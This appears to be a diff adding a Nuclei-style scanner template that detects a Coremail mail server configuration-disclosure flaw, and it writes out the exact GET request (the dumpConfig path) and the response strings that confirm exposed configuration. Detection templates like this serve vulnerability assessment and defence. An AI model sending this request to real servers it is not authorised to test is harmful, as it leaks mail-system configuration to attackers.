@@ -1,0 +1,31 @@
+id: coremail-config-disclosure
+name: Coremail - Config Discovery
+author: princechaddha
+severity: high
+description: Coremail configuration information was discovered.
+tags:
+- config
+- exposure
+- coremail
+- vuln
+- nuclei
+references:
+- https://www.secpulse.com/archives/107611.html
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /mailsms/s?func=ADMIN:appState&dumpConfig=/
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <object name="cm_md_db">
+    - containerDefinitions
+    - <string name="User">coremail</string>
+    - <string name="EnableCoremailSmtp">
+  - type: status
+    status:
+    - 200
